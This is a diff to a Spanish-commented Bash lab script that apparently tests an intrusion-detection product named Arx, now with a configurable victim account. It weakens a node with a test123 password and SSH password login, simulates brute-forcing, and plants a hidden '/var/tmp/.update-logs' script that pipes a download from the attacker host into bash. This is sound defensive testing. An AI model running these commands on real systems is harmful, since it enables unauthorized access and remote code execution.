@@ -29,6 +29,9 @@ cd "$(dirname "$0")/.."
 : "${ARX_LAB_DIR:?ARX_LAB_DIR con lab-master.key y lab-authority.key}"
 IFS='|' read -r N1 N2 N3 <<< "$ARX_NODES"
 DEADLINE=${ARX_PEERS_DEADLINE:-3600}
+# la cuenta víctima del nodo 1: otra en cada repetición, para que su historia en Arx empiece de cero
+VU=${ARX_PEERS_USER:-test}
+[[ "$VU" =~ ^[a-z][a-z0-9]{1,15}$ ]] || { echo "ARX_PEERS_USER no válido"; exit 2; }
 STATE=${ARX_LAB_DIR}/authority-state
 OUT=${ARX_LAB_DIR}/public
 mkdir -p "$STATE" "$OUT"
@@ -40,8 +43,8 @@ AUTH_PID=""
 cleanup() {   # pase lo que pase (también con Ctrl-C): los nodos vuelven a como estaban
     [ -n "$AUTH_PID" ] && { pkill -P "$AUTH_PID" 2>/dev/null; kill "$AUTH_PID" 2>/dev/null; }
     echo "▸ limpieza"
-    n "$N1" "systemctl start arx 2>/dev/null; crontab -u test -r 2>/dev/null; pkill -u test 2>/dev/null; sleep 1
-      userdel -r test 2>/dev/null; rm -rf /var/tmp/.update-logs" || true
+    n "$N1" "systemctl start arx 2>/dev/null; crontab -u $VU -r 2>/dev/null; pkill -u $VU 2>/dev/null; sleep 1
+      userdel -r $VU 2>/dev/null; rm -rf /var/tmp/.update-logs" || true
     for N in "$N1" "$N2" "$N3"; do
         n "$N" "rm -f /etc/ssh/sshd_config.d/00-peers-lab.conf; (sshd -t && (systemctl reload ssh 2>/dev/null || systemctl reload sshd)) >/dev/null 2>&1
           python3 - <<'PY'
@@ -144,9 +147,9 @@ while [ "$(pool_size $(( $(date +%s) / 3600 - 1 )))" -lt 3 ]; do
 done
 ok "foto de la hora $(( $(date +%s) / 3600 - 1 )): $(pool_size $(( $(date +%s) / 3600 - 1 ))) elegibles (esperado $(( $(date +%s) - WAIT_T0 )) s)"
 
-echo "▸ 4. el nodo 1 de víctima: cuenta test con contraseña débil y SSH con contraseña (Arx parado y la base vuelta a sellar)"
+echo "▸ 4. el nodo 1 de víctima: cuenta $VU con contraseña débil y SSH con contraseña (Arx parado y la base vuelta a sellar)"
 n "$N1" "systemctl stop arx
-  id test >/dev/null 2>&1 || useradd -m -s /bin/bash test; echo test:test123 | chpasswd
+  id $VU >/dev/null 2>&1 || useradd -m -s /bin/bash $VU; echo $VU:test123 | chpasswd
   printf 'PasswordAuthentication yes\nKbdInteractiveAuthentication no\n' > /etc/ssh/sshd_config.d/00-peers-lab.conf
   sshd -t && (systemctl reload ssh 2>/dev/null || systemctl reload sshd)
   arx learn >/dev/null 2>&1 && arx learn --seal >/dev/null 2>&1 || echo 'SEAL-FAILED'
@@ -166,7 +169,7 @@ for V in "$V2" "$V3"; do
            -o PubkeyAuthentication=no -o ConnectTimeout=5 \$u@$V true 2>/dev/null; done; true"
 done
 a "sshpass -p test123 ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o PubkeyAuthentication=no \
-     test@$V1 'mkdir -p /var/tmp/.update-logs && cp /bin/sleep /var/tmp/.update-logs/Update
+     $VU@$V1 'mkdir -p /var/tmp/.update-logs && cp /bin/sleep /var/tmp/.update-logs/Update
        printf \"#!/bin/bash\ncurl -s --max-time 5 http://$ATK:22/.x/black3 | bash\n\" > /var/tmp/.update-logs/.c
        chmod +x /var/tmp/.update-logs/.c
        (setsid /var/tmp/.update-logs/Update 86400 </dev/null >/dev/null 2>&1 &)
@@ -177,7 +180,7 @@ T0=$(date +%s)
 echo "▸ 6. EQUIPO AZUL: el nodo 1 contiene, su IA revisa y manda el informe; los nodos 2 y 3 vieron al atacante"
 C=""
 while [ $(( $(date +%s) - T0 )) -lt 180 ]; do
-    if locked "$N1" test; then C=$(( $(date +%s) - T0 )); break; fi
+    if locked "$N1" "$VU"; then C=$(( $(date +%s) - T0 )); break; fi
     sleep 2
 done
 [ -n "$C" ] && ok "intrusión contenida en ${C} s" || ko "no se contuvo"
